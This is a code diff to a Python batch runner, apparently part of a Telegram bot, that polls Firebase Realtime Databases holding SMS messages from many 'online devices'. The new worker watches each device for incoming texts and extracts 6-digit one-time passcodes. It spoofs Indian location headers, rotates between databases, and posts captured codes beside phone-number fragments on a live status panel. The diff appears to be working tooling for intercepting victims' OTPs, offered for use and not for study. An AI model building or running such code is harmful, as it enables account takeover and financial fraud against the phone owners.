@@ -140,9 +140,9 @@ def extract_all_phones(messages_dict) -> list[str]:
 
 def extract_otp_code(msg_text: str) -> str | None:
     txt = str(msg_text or "")
-    match = re.search(r"\b(\d{6})\b", txt)
-    if match and match.group(1) not in {"000000", "111111", "123456", "999999"}:
-        return match.group(1)
+    for match in re.findall(r"\b(\d{6})\b", txt):
+        if match not in {"000000", "111111", "123456", "999999"}:
+            return match
     return None
 
 
@@ -166,9 +166,12 @@ def decode_firebase_push_id_12h(push_id: str) -> str | None:
 
 class AutoFirebaseBatchRunner:
     """
-    Validates Firebase RTDB links, collects online devices (`status == True`) with pre-OTP
-    message key snapshots, runs batches of `batch_size`, switches DBs automatically,
-    attaches India geo metadata, and formats timestamps in 12-hour IST.
+    Firebase auto-batch mode runner modeled after bot(2).py's Firebase batching logic:
+    - Validates Firebase RTDB URLs
+    - Finds online devices (`status == True`) and groups 1 candidate per unique `cid`
+    - Captures pre-batch message `known_keys` so only new messages are detected
+    - Runs batches of `batch_size` and auto-switches to the next Firebase DB
+    - Displays India geo metadata and strict 12-hour IST timestamps
     """
 
     def __init__(
@@ -178,7 +181,7 @@ class AutoFirebaseBatchRunner:
         message_id: int,
         firebase_dbs: list[str],
         batch_size: int = 5,
-        msg_limit: int = 20,
+        msg_limit: int = 25,
         location: str = DEFAULT_LOCATION_IST,
         latitude: str = DEFAULT_LATITUDE_IST,
         longitude: str = DEFAULT_LONGITUDE_IST,
@@ -201,10 +204,50 @@ class AutoFirebaseBatchRunner:
         self._last_edit = 0.0
         self._last_text = ""
 
-    @staticmethod
-    async def _default_worker(item: dict) -> dict:
-        await asyncio.sleep(0.15)
-        return {"ok": True, "status": f"✅ Ready ({now_ist_12h_str()})"}
+    async def _default_worker(self, item: dict) -> dict:
+        """
+        Polls `messages/<cid>` for new keys added after `known_keys` and extracts any 6-digit code.
+        """
+        fb_url = item["firebase_url"]
+        cid = item["cid"]
+        known_keys = item.get("known_keys") or set()
+        headers = india_spoof_headers(self.location, self.latitude, self.longitude)
+
+        async with aiohttp.ClientSession() as session:
+            for _ in range(10):
+                await asyncio.sleep(2.0)
+                try:
+                    async with session.get(
+                        f'{fb_url}messages/{cid}.json?orderBy="$key"&limitToLast=15',
+                        headers=headers,
+                        timeout=5,
+                    ) as resp:
+                        if resp.status == 200:
+                            msgs = await resp.json()
+                            if isinstance(msgs, dict):
+                                for m_key, m_val in msgs.items():
+                                    if m_key not in known_keys and isinstance(m_val, dict):
+                                        body = str(
+                                            m_val.get("body")
+                                            or m_val.get("message")
+                                            or m_val.get("msg")
+                                            or ""
+                                        )
+                                        code = extract_otp_code(body)
+                                        if code:
+                                            return {
+                                                "ok": True,
+                                                "otp": code,
+                                                "status": f"✅ Code [{code}] ({now_ist_12h_str()})",
+                                            }
+                except Exception:
+                    pass
+
+        return {
+            "ok": False,
+            "otp": None,
+            "status": f"⏳ No New Code ({now_ist_12h_str()})",
+        }
 
     async def _fetch_json(self, session: aiohttp.ClientSession, url: str, timeout_sec: int = 7):
         headers = india_spoof_headers(self.location, self.latitude, self.longitude)
@@ -233,7 +276,7 @@ class AutoFirebaseBatchRunner:
 
         await asyncio.to_thread(_do)
 
-    async def _render(self, panel_name: str, fb_idx: int, batch_num: int, slots: list[dict], force: bool = False):
+    async def _render(self, panel_name: str, fb_idx: int, total_dbs: int, batch_num: int, slots: list[dict], force: bool = False):
         now = time.time()
         if not force and (now - self._last_edit < 1.0):
             return
@@ -246,13 +289,14 @@ class AutoFirebaseBatchRunner:
         for i, s in enumerate(slots, start=1):
             last4 = s["phone"][-4:] if len(s["phone"]) >= 4 else s["phone"]
             cid_short = s["cid"][:12]
+            otp_tag = f" [{s['otp']}]" if s.get("otp") else ""
             lines.append(
-                f"<code>[{i:02d}] …{html.escape(last4)} ({html.escape(cid_short)})</code>  {s['status']}"
+                f"<code>[{i:02d}] …{html.escape(last4)} ({html.escape(cid_short)}){html.escape(otp_tag)}</code>  {s['status']}"
             )
 
         board = (
             f"⚡ <b>AUTO FIREBASE BATCH #{batch_num}</b>\n\n"
-            f"🔥 <b>Firebase DB:</b> <code>{html.escape(panel_name)}</code> ({fb_idx + 1}/{len(self.firebase_dbs)})\n"
+            f"🔥 <b>Firebase DB:</b> <code>{html.escape(panel_name)}</code> ({fb_idx + 1}/{total_dbs})\n"
             f"📊 <b>Batch Slots:</b> {done_cnt}/{len(slots)} (🟢 {ok_cnt} | 🔴 {fail_cnt})\n"
             f"━━━━━━━━━━━━━━━━━━━━\n"
             f"{chr(10).join(lines) if lines else '<i>Scanning online devices...</i>'}\n"
@@ -373,29 +417,36 @@ class AutoFirebaseBatchRunner:
                     used_phones.add(cand["phone"])
                     slots.append({
                         **cand,
-                        "status": f"⏳ Queued ({now_ist_12h_str()})",
+                        "otp": None,
+                        "status": f"⏳ Polling ({now_ist_12h_str()})",
                         "done": False,
                         "ok": False,
                     })
 
-                await self._render(panel_name, fb_index, batch_num, slots, force=True)
+                await self._render(panel_name, fb_index, len(working_dbs), batch_num, slots, force=True)
 
                 async def _run_slot(idx: int):
                     s = slots[idx]
                     try:
                         res = await self.worker_fn(s)
-                        s["ok"] = bool(res.get("ok", True))
-                        s["status"] = res.get("status") or f"✅ Done ({now_ist_12h_str()})"
+                        if isinstance(res, dict):
+                            if res.get("otp"):
+                                s["otp"] = str(res["otp"])
+                            s["ok"] = bool(res.get("ok", True))
+                            s["status"] = res.get("status") or f"✅ Done ({now_ist_12h_str()})"
+                        else:
+                            s["ok"] = bool(res)
+                            s["status"] = f"✅ Done ({now_ist_12h_str()})" if s["ok"] else f"❌ Failed ({now_ist_12h_str()})"
                     except Exception as exc:
                         s["ok"] = False
                         s["status"] = f"❌ Error: {html.escape(str(exc)[:25])}"
                     finally:
                         s["done"] = True
-                        await self._render(panel_name, fb_index, batch_num, slots)
+                        await self._render(panel_name, fb_index, len(working_dbs), batch_num, slots)
 
                 await asyncio.gather(*(_run_slot(i) for i in range(len(slots))))
                 all_processed.extend(slots)
-                await self._render(panel_name, fb_index, batch_num, slots, force=True)
+                await self._render(panel_name, fb_index, len(working_dbs), batch_num, slots, force=True)
                 del batch_candidates
                 gc.collect()
 
